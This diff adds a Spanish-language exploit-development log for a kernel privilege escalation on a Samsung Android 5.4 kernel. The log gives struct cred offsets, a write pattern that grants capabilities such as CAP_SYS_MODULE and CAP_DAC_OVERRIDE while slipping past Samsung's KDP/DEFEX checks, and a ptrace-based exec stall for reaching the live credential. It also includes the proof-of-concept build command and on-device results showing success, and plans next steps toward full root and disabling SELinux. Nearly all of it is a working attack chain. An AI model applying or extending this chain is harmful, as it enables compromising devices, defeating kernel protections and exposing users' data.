@@ -1,0 +1,154 @@
+Sesión 7 — Ruta B: cap-only cred (2026-12-19)
+=============================================
+
+REFERENCIA: exploits/S24U-99491-RootTimer (Samsung S24U / DZK2 / 6.1.145)
+--------------------------------------------------------------------------
+- El camino que falla en KDP es el cambio de identidad: EL2 aplica
+  uid_checking y rechaza la transición uid>1000 -> 0 (priv_escalation_abort
+  -> watchdog TZ; en nuestro caso el reboot de Sesión 6-bis, donde zeroamos
+  uid/euid antes del commit_creds -> prepare_ro_creds -> uh_call).
+- La ruta cap-only NO toca ningún campo de identidad (uid/gid/euid/egid/
+  suid/sgid/fsuid/fsgid/securebits). Sólo añade bits de capacidad en
+  bprm->cred (cred_jar normal, aún no commiteado). KDP/DEFEX permiten
+  cambios de caps con identidad intacta; commit_creds -> prepare_ro_creds
+  copia las caps a la RO cred y el commit completa sin watchdog.
+- S24U evict_caps(): escribe 6 bytes 0xff en cada campo de cap
+  (cap_inh, cap_prm, cap_eff, cap_bset, cap_amb) -> 0x0000ffffffffffff,
+  uid/euid quedan en 2000. Su primitiva de escritura es EV_PWR sobre un
+  registro input_event (6 bytes 0xff), distinta de la nuestra.
+- gsmchen (S25+ 6.6, 5/5): usa sólo 3 fixed words (cred+0x36/+0x3a/+0x4a en
+  su layout) sin tocar uid; el hijo queda uid=2000 con CapEff; luego
+  cap_raise() con capset y ksu_finish() en el mismo proceso (finit_module).
+- Importante: fork+exec con identidad no-root y sin file caps pierde
+  cap_effective al re-ejecutar (pP'=pE'=ambient; CapAmb=0) -> las
+  operaciones privilegiadas deben hacerse in-process (syscalls) o con
+  bifurcación sin exec, como hace S24U (ksu_boot_inline).
+
+OFFSETS struct cred EN ESTE 5.4 (confirmados en sesiones 5/6-bis)
+-----------------------------------------------------------------
+  uid +0x04, gid +0x08, suid +0x0c, sgid +0x10,
+  euid +0x14, egid +0x18, fsuid +0x1c, fsgid +0x20,
+  securebits +0x24,
+  cap_inheritable +0x28, cap_permitted +0x30,
+  cap_effective +0x38, cap_bset +0x40, cap_ambient +0x48,
+  security +0x78. (KDP RO cred: mismo layout en primeros 0xa8.)
+
+PATRÓN DE CAPS ALCANZABLE CON NUESTRA PRIMITIVA
+-----------------------------------------------
+W = 0x00000000000e0005 (bytes 05 00 0e 00 00 00 00 00) o 8 ceros.
+Escrituras solapadas a X-2, X+2, X+6 construyen para un campo de 8 bytes
+en X el patrón 0e 00 05 00 0e 00 05 00 = 0x0005000e0005000e.
+
+Para cap_effective (X=0x38): escrituras fixed en B+0x36, B+0x3a, B+0x3e:
+  cap_effective = 0x0005000e0005000e
+  cap_bset      = 0x000000000000000e
+  cap_permitted = 0x0005000000000000 (bits 48/50, > cap_last_cap=37; inocuos)
+  cap_inheritable=0, cap_ambient=0
+Bits útiles decodificados:
+  bit 1  CAP_DAC_OVERRIDE
+  bit 2  CAP_DAC_READ_SEARCH
+  bit 3  CAP_FOWNER
+  bit 16 CAP_SYS_MODULE
+  bit 18 CAP_SYS_CHROOT
+  bit 33 CAP_MAC_ADMIN
+  bit 34 CAP_SYSLOG
+  bit 35 CAP_WAKE_ALARM
+  (bits 48,50 no existen en 5.4, cap_last_cap=37)
+No incluye: CAP_SETUID(7), CAP_SETGID(6), CAP_SYS_ADMIN(21),
+CAP_SYS_PTRACE(19), CAP_NET_ADMIN(12). Con la primitiva W/0 no se pueden
+formar los bits 6/7/21 (cada byte sólo puede ser 00, 05 o 0e).
+Nota: otra alineación (W en B+0x38) produce bits 0,2,17,18,19
+(CHOWN, DAC_READ_SEARCH, SYS_RAWIO, SYS_CHROOT, SYS_PTRACE); se puede
+diseñar el patrón según el objetivo.
+
+SUFICIENCIA PRÁCTICA
+--------------------
+Con CapEff=0x0005000e0005000e, uid sigue 2000:
+  - DAC_OVERRIDE/DAC_READ_SEARCH/FOWNER: bypass DAC completo en ficheros
+    (equivale a root para /data/adb, /system, etc. sujeto a SELinux).
+  - SYS_MODULE: finit_module/init_module -> cargar módulo KDP-compatible
+    (ruta C) y obtener uid 0 real vía ese módulo/su.
+  - MAC_ADMIN: operaciones selinuxfs (setenforce/setbool) si la política las
+    permite; con SELinux Enforcing la política puede denegar igualmente.
+  - SYSLOG: klogctl/dmesg.
+  - SYS_CHROOT.
+No permite setuid(0) ni mount. Para "shell root uid=0" hace falta combinar
+con la ruta C (módulo) o buscar otra vía de identidad.
+
+MECANISMO DE STALL USADO (SIN LEASES, para no repetir Sesión 6-bis)
+-------------------------------------------------------------------
+Adaptado de S24U spawn_stalled_child/evict_*:
+- fork de un proceso líder (p) que crea un hilo no-líder (t) con clone
+  (CLONE_THREAD...). El padre del exploit hace PTRACE_ATTACH a p y arma
+  PTRACE_O_TRACEEXIT; luego permite que t haga execve("/proc/self/exe wait").
+- En execve de un hilo no-líder, de_thread() (dentro de flush_old_exec, en
+  load_elf_binary) mata al líder y espera su salida. Con el líder detenido en
+  PTRACE_EVENT_EXIT (SIGTRAP), de_thread queda bloqueado justo:
+    * después de prepare_binprm/security_bprm_set_creds/cap_bprm_set_creds
+      (0x105512b4 / cap_bprm_set_creds 0x1077f230)
+    * después de open_exec(interpreter) (load_elf_binary 0x100a5690 / .71 0x100bba8c)
+    * antes de setup_new_exec/install_exec_creds/commit_creds (0x100a5824)
+  => bprm->cred es un cred normal de cred_jar, vivo y escribible.
+- El trace kmem (type 233, prepare_creds+0x20, req 0xa8, pid=etid) devuelve el
+  bprm->cred (aquí 1 único candidato, count=1).
+- Se escriben sólo las 3 palabras de caps; PTRACE_DETACH del líder deja morir
+  al líder -> de_thread continúa -> commit_creds(B) -> prepare_ro_creds(B)
+  copia identidad intacta + caps -> cred RO KDP.
+
+IMPLEMENTACIÓN
+--------------
+  exploits/CVE-2026-99491-5.4-root/src/caponly.c   (nuevo, sin leases)
+  builds/poc_caponly  (ELF aarch64 PIE dinámico, 82,992 B)
+Compilación:
+  aarch64-linux-android34-clang -O2 -g -Wall -Wextra -Wno-unused-parameter \
+    -fPIE -fstack-protector-strong -pie \
+    -o builds/poc_caponly exploits/CVE-2026-99491-5.4-root/src/caponly.c
+Modos:
+  --dry        : stall + trace + release, SIN escribir cred (solo validación)
+  --write-caps : stall + 3 fixed writes en B+0x36/+0x3a/+0x3e + release
+  wait_child_main comandos: 'p' ids[4], 'V' texto Cap*, 'I' ids+CapEff, 'Q'.
+
+RESULTADOS EN DISPOSITIVO (2026-12-19, build G990U3UESOIZK2)
+------------------------------------------------------------
+Estado: SELinux Enforcing (tras reboot de 6-bis), slide de este boot 0xa8000
+(worker.func=0xffffffc01186bc94; site runtime 0xffffffc0103d8d74,
+low21=0x1d8d74).
+
+1) Dry run (logs/poc_caponly_dry_20261219-172251.txt):
+   - PTRACE_EVENT_EXIT/de_thread stall OK: pid=16682 etid=16683.
+   - trace: pidhit=24 typehit=24 reqhit=1 sitehit=1 ptrs=1
+     cand 1 = 0xffffff813aff49c0 (count=1) -> bprm->cred.
+   - release OK, hello OK.
+   - child uid=2000 euid=2000 gid=2000 egid=2000
+     CapInh=0 CapPrm=0 CapEff=0 CapBnd=0x8000c0 CapAmb=0
+   - exit status 0; RUN_RC=0; getenforce Enforcing; sin panic.
+
+2) Cap-only write (logs/poc_caponly_write_20261219-172257.txt):
+   - stall OK: pid=16693 etid=16694.
+   - trace: 1 candidato 0xffffff813aff46c0 (count=1).
+   - fixed @ 0xffffff813aff46f6 / 46fa / 46fe: los 3 con sw=1 nv=1
+     (reclaim verificado por residuo).
+   - release OK, hello OK (exec completó y commit_creds->prepare_ro_creds
+     NO causó panic ni watchdog).
+   - child: uid=2000 euid=2000 gid=2000 egid=2000
+     CapInh: 0000000000000000
+     CapPrm: 0005000000000000
+     CapEff: 0005000e0005000e
+     CapBnd: 000000000000000e
+     CapAmb: 0000000000000000
+   - exit status 0; RUN_RC=0; getenforce Enforcing antes y después;
+     dispositivo estable (uptime continuo, sin reboot).
+
+CONCLUSIÓN RUTA B
+-----------------
+VIABLE Y PROBADA EN 5.4. KDP acepta el cred con identidad intacta y caps
+añadidas; commit_creds/prepare_ro_creds completan sin panic. El hijo queda
+con uid/euid=2000 y CapEff=0x0005000e0005000e (incluye CAP_SYS_MODULE y
+CAP_DAC_OVERRIDE). Próximo paso natural: realizar in-process (sin exec) las
+operaciones privilegiadas, p.ej. finit_module de un módulo KDP-compatible
+(ruta C) para obtener uid=0 real, o abrir ventana SELinux permissive con la
+primitiva de escritura existente antes de finit_module si la política lo
+exige.
+Mejora opcional futura: escribir también cap_permitted (X=0x30 -> writes en
+B+0x2e/+0x32/+0x36, y limpiar cap_inheritable con zero en B+0x28) para dejar
+CapPrm=CapEff y evitar los bits 48/50 actuales.
